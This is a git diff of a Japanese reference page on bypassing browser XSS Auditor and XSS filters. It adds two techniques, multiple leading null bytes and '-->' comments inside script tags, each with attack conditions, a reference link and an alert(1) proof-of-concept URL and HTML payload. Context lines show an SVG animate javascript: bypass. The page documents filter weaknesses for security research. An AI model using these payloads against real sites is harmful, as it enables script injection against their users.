@@ -19,6 +19,8 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
   - [バイパス](#バイパス)
     - [&lt;object&gt;と&lt;param name=url/code&gt;の利用(Chromeのみ)](#objectとparam-nameurlcodeの利用chromeのみ)
     - [SVGアニメーションのvalues属性の利用](#svgアニメーションのvalues属性の利用)
+    - [複数のnull文字の利用](#複数のnull文字の利用)
+    - [scriptタグ内の--&gt;によるコメントの利用](#scriptタグ内の--によるコメントの利用)
     - [半端なscriptタグの閉じタグの利用(Chromeのみ)](#半端なscriptタグの閉じタグの利用chromeのみ)
     - [半端なbaseタグの利用(Safariのみ)](#半端なbaseタグの利用safariのみ)
       - [Flashの利用](#flashの利用)
@@ -204,6 +206,36 @@ https://vulnerabledoma.in/bypass/text?q=%3Csvg%20xmlns:xlink=http://www.w3.org/1
 ```html
 <svg xmlns:xlink=http://www.w3.org/1999/xlink><animate xlink:href=#x attributeName="xlink:href" values="&#x3000;javascript:alert(1)" /><a id=x><rect width=100 height=100 /></a>
 ```
+### 複数のnull文字の利用
+攻撃可能条件:
+1. 任意のタグが書けるXSSがある
+2. nullバイトが出力される
+3. 直前に空白文字がない
+
+参考URL:
+* https://twitter.com/0rbz_/status/896896095862669312
+
+PoC:
+
+https://vulnerabledoma.in/bypass/text?q=%00%00%00%00%00%00%00%3Cscript%3Ealert(1)%3C/script%3E
+```html
+[0x00][0x00][0x00][0x00][0x00][0x00][0x00]<script>alert(1)</script>
+```
+### scriptタグ内の`-->`によるコメントの利用
+攻撃可能条件:
+1. 任意のタグが書けるXSSがある
+2. 後続に改行をはさまずscriptタグの閉じタグがある
+
+参考URL:
+* https://bugs.chromium.org/p/chromium/issues/detail?id=753307
+
+PoC:
+
+https://vulnerabledoma.in/bypass/text?type=9&q=%3Cscript%3Ealert(1)%0A--%3E
+```html
+<div><script>alert(1)
+--></div><script src=/test.js></script>
+```
 ### 半端なscriptタグの閉じタグの利用(Chromeのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
@@ -218,7 +250,6 @@ https://vulnerabledoma.in/bypass/text?type=4&q=%3Cscript%3Ealert(1)%3C/script
 ```html
 <div> <script>alert(1)</script </div><div id="x"></div>
 ```
-
 ### 半端なbaseタグの利用(Safariのみ)
 
 #### Flashの利用
